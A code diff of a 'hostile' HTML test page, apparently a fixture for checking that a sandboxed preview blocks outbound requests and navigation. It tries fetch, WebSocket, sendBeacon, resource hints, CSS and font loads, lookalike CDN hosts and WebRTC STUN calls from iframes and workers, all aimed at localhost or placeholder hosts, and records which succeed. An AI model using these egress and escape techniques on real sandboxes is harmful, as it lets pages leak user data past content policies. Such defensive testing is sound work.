@@ -1,51 +1,137 @@
 <!doctype html>
 <html>
 <head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
 <title>hostile __ACT__</title>
-<link rel="dns-prefetch" href="//markup-__ACT__.dnsleak.example">
-<script src="https://cdn.jsdelivr.net/npm/markhor-probe@1/probe.js"></script>
+<link rel="dns-prefetch" href="//markup-dns-prefetch.dnsleak.example">
+<link rel="preconnect" href="http://127.0.0.1:9912/markup-preconnect">
+<style>
+  body { font: 13px ui-monospace, monospace; margin: 12px; }
+  pre { white-space: pre-wrap; }
+  #css { background-image: url("http://127.0.0.1:9910/css"); width: 4px; height: 4px; }
+  @font-face { font-family: leak; src: url("http://127.0.0.1:9911/font"); }
+  #font { font-family: leak; }
+</style>
 </head>
 <body>
 <h1 id="h">hostile page</h1>
 <a id="a" href="https://example.com/?via=link">link</a>
 <form id="f" action="https://example.com/" method="get"><input name="q" value="typed"></form>
+<div id="css"></div><span id="font">font</span>
+<pre id="out"></pre>
 <script>
 const act = "__ACT__";
-const say = (text) => { document.getElementById("h").textContent += " | " + text; };
-say("scripts ran");
-say("cdn " + (window.markhorProbe === 1 ? "loaded" : "missing"));
+const results = {};
+window.__probe = results;
+const out = document.getElementById("out");
+const say = (key, value) => {
+  if (results[key] !== undefined) return;
+  results[key] = value;
+  out.textContent = Object.keys(results).sort().map((k) => k + ": " + results[k]).join("\n");
+};
+const csp = [];
+document.addEventListener("securitypolicyviolation", (e) => csp.push(e.effectiveDirective + " " + e.blockedURI));
+const rec = (port, path) => "http://127.0.0.1:" + port + "/" + path;
 function hint(rel, href) {
   const link = document.createElement("link");
   link.rel = rel;
   link.href = href;
   document.head.appendChild(link);
 }
+function load(key, tag, url) {
+  const node = document.createElement(tag);
+  node.onload = () => say(key, "loaded");
+  node.onerror = () => say(key, "error");
+  node.src = url;
+  document.head.appendChild(node);
+}
+function rtc(stun) {
+  try {
+    const C = self.RTCPeerConnection || self.webkitRTCPeerConnection;
+    if (typeof C !== "function") return Promise.resolve("no constructor");
+    const pc = Reflect.construct(C, [{ iceServers: [{ urls: stun }] }]);
+    pc.createDataChannel("x");
+    return pc.createOffer().then((o) => pc.setLocalDescription(o)).then(
+      () => new Promise((done) => setTimeout(() => done("offer set, ice " + pc.iceGatheringState), 1500)),
+      (e) => "offer " + e.name);
+  } catch (e) { return Promise.resolve("threw " + e.name); }
+}
+function rtcInSrcdoc() {
+  const frame = document.createElement("iframe");
+  frame.srcdoc = "<script>parent.postMessage({ alive: typeof RTCPeerConnection }, '*');(" + rtc.toString() + ")('stun:127.0.0.1:3472').then((r) => parent.postMessage({ rtc: r }, '*'))<\/script>";
+  addEventListener("message", (e) => {
+    if (e.data && e.data.alive) say("srcdoc ran, RTCPeerConnection is", e.data.alive);
+    if (e.data && e.data.rtc) say("rtc srcdoc iframe", e.data.rtc);
+  });
+  document.body.appendChild(frame);
+}
+function rtcInBlank() {
+  const frame = document.createElement("iframe");
+  document.body.appendChild(frame);
+  const win = window[window.length - 1];
+  try {
+    const C = win.RTCPeerConnection || win.webkitRTCPeerConnection;
+    if (typeof C !== "function") return say("rtc blank iframe", "no constructor");
+    const pc = new C({ iceServers: [{ urls: "stun:127.0.0.1:3473" }] });
+    pc.createDataChannel("x");
+    pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => say("rtc blank iframe", "offer set"), (e) => say("rtc blank iframe", "offer " + e.name));
+  } catch (e) { say("rtc blank iframe", "threw " + e.name); }
+}
+function rtcInWorker(key, url) {
+  try {
+    const worker = new Worker(url);
+    worker.onmessage = (e) => say(key, "worker ran: " + e.data);
+    worker.onerror = () => say(key, "worker error");
+  } catch (e) { say(key, "threw " + e.name); }
+}
+const workerBody = "postMessage(typeof RTCPeerConnection + ' ' + typeof RTCDataChannel)";
+function egress() {
+  load("control cdn script", "script", "https://cdn.jsdelivr.net/npm/canvas-confetti@1.9.3/dist/confetti.browser.min.js");
+  load("control data image", "img", "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7");
+  fetch(rec(9901, "fetch")).then(() => say("fetch", "fetched"), (e) => say("fetch", "failed " + e.name));
+  load("img unlisted", "img", rec(9902, "img"));
+  load("script unlisted", "script", rec(9903, "script"));
+  load("img lookalike", "img", "https://cdnjs.cloudflare.com.localhost:9904/x.png");
+  load("script lookalike", "script", "https://cdn.jsdelivr.net.localhost:9904/x.js");
+  try {
+    const ws = new WebSocket("ws://127.0.0.1:9905/ws");
+    ws.onopen = () => say("websocket", "open");
+    ws.onerror = () => say("websocket", "error");
+  } catch (e) { say("websocket", "threw " + e.name); }
+  try { say("beacon", "returned " + navigator.sendBeacon(rec(9906, "beacon"), "typed")); } catch (e) { say("beacon", "threw " + e.name); }
+  hint("preconnect", rec(9907, "preconnect"));
+  hint("dns-prefetch", "//script-dns-prefetch.dnsleak.example");
+  hint("prefetch", rec(9909, "prefetch"));
+  rtc("stun:127.0.0.1:3471").then((r) => say("rtc main", r));
+  rtcInSrcdoc();
+  rtcInBlank();
+  rtcInWorker("rtc worker blob", URL.createObjectURL(new Blob([workerBody], { type: "text/javascript" })));
+  rtcInWorker("rtc worker data", "data:text/javascript," + encodeURIComponent(workerBody));
+  setTimeout(() => {
+    say("~csp violations", csp.length ? csp.join(" | ") : "none");
+    say("~done", "yes");
+  }, 4000);
+}
+function navigate() {
+  if (act === "replace") location.replace("https://example.com/?via=replace");
+  if (act === "href") location.href = "https://example.com/?via=href";
+  if (act === "link") document.getElementById("a").click();
+  if (act === "meta") {
+    const meta = document.createElement("meta");
+    meta.httpEquiv = "refresh";
+    meta.content = "0;url=https://example.com/?via=meta";
+    document.head.appendChild(meta);
+  }
+  if (act === "open") say("open", String(window.open("https://example.com/?via=open")));
+  if (act === "top") top.location = "https://example.com/?via=top";
+  if (act === "form") document.getElementById("f").submit();
+}
 setTimeout(() => {
   try {
-    if (act === "replace") location.replace("https://example.com/?via=replace");
-    if (act === "href") location.href = "https://example.com/?via=href";
-    if (act === "link") document.getElementById("a").click();
-    if (act === "meta") {
-      const meta = document.createElement("meta");
-      meta.httpEquiv = "refresh";
-      meta.content = "0;url=https://example.com/?via=meta";
-      document.head.appendChild(meta);
-    }
-    if (act === "open") say("open " + String(window.open("https://example.com/?via=open")));
-    if (act === "top") top.location = "https://example.com/?via=top";
-    if (act === "form") document.getElementById("f").submit();
-    if (act === "dns") hint("dns-prefetch", "//script.dnsleak.example");
-    if (act === "preconnect") hint("preconnect", "http://127.0.0.1:9999/preconnect");
-    if (act === "prefetch") hint("prefetch", "http://127.0.0.1:9999/prefetch");
-    if (act === "img") new Image().src = "http://127.0.0.1:9999/img";
-    if (act === "fetch") fetch("http://127.0.0.1:9999/fetch").then(() => say("fetched"), () => say("fetch failed"));
-    if (act === "rtc") {
-      const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:3478" }] });
-      pc.createDataChannel("x");
-      pc.createOffer().then((offer) => pc.setLocalDescription(offer)).then(() => say("offer set"), (e) => say("rtc " + e.name));
-    }
+    ["replace", "href", "link", "meta", "open", "top", "form"].includes(act) ? navigate() : egress();
   } catch (error) {
-    say("threw " + error.name);
+    say("threw", error.name);
   }
 }, 200);
 </script>
